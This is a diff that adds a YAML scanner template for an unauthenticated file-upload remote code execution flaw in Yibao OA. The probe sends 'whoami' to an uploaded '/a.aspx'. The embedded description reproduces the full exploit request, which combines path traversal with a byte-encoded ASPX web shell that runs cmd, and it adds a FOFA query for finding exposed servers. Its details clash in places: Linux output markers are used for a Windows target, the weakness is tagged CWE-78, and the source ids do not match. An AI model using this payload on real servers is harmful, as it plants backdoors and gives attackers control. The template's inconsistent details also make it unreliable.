@@ -1,0 +1,114 @@
+Id:
+VulnIde: 'vuln-Tss-6996'
+Name: 'Y6-2易宝-OA-文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/a.aspx'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      cmd=whoami
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Y6-2易宝-OA-文件上传
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EY6-2易宝-OA-文件上传%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3E易宝OA系统UploadFile、BasicService.asmx等接口处存在文件上传漏洞，未授权的攻击者可以上传恶意后门程序执行任意代码，获取服务器权限%3C/p%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725973407521852.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3EFOFA：app="顶讯科技-易宝OA系统"%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3Epayload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /api/files/UploadFile HTTP/1.1
+  Host: your-ip
+  Accept-Encoding: gzip
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 1926
+  token=zxh&FileName=/../../manager/a.aspx&pathType=1&fs=[60,37,64,32,80,97,103,101,32,76,97,110,103,117,97,103,101,61,34,74,115,99,114,105,112,116,34,32,118,97,108,105,100,97,116,101,82,101,113,117,101,115,116,61,34,102,97,108,115,101,34,32,37,62,10,60,37,10,118,97,114,32,99,61,110,101,119,32,83,121,115,116,101,109,46,68,105,97,103,110,111,115,116,105,99,115,46,80,114,111,99,101,115,115,83,116,97,114,116,73,110,102,111,40,34,99,109,100,34,41,59,10,118,97,114,32,101,61
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-17873）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=117873
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725973407521852.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725973411511662.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725973414418646.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Y6-2易宝-OA-文件上传
+    Description: |
+      【语料描述】Y6-2易宝-OA-文件上传
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EY6-2易宝-OA-文件上传%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3E易宝OA系统UploadFile、BasicService.asmx等接口处存在文件上传漏洞，未授权的攻击者可以上传恶意后门程序执行任意代码，获取服务器权限%3C/p%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725973407521852.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3EFOFA：app="顶讯科技-易宝OA系统"%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3Epayload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /api/files/UploadFile HTTP/1.1
+      Host: your-ip
+      Accept-Encoding: gzip
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 1926
+      token=zxh&FileName=/../../manager/a.aspx&pathType=1&fs=[60,37,64,32,80,97,103,101,32,76,97,110,103,117,97,103,101,61,34,74,115,99,114,105,112,116,34,32,118,97,108,105,100,97,116,101,82,101,113,117,101,115,116,61,34,102,97,108,115,101,34,32,37,62,10,60,37,10,118,97,114,32,99,61,110,101,119,32,83,121,115,116,101,109,46,68,105,97,103,110,111,115,116,105,99,115,46,80,114,111,99,101,115,115,83,116,97,114,116,73,110,102,111,40,34,99,109,100,34,41,59,10,118,97,114,32,101,61
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-17873）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-17873)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-17873). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
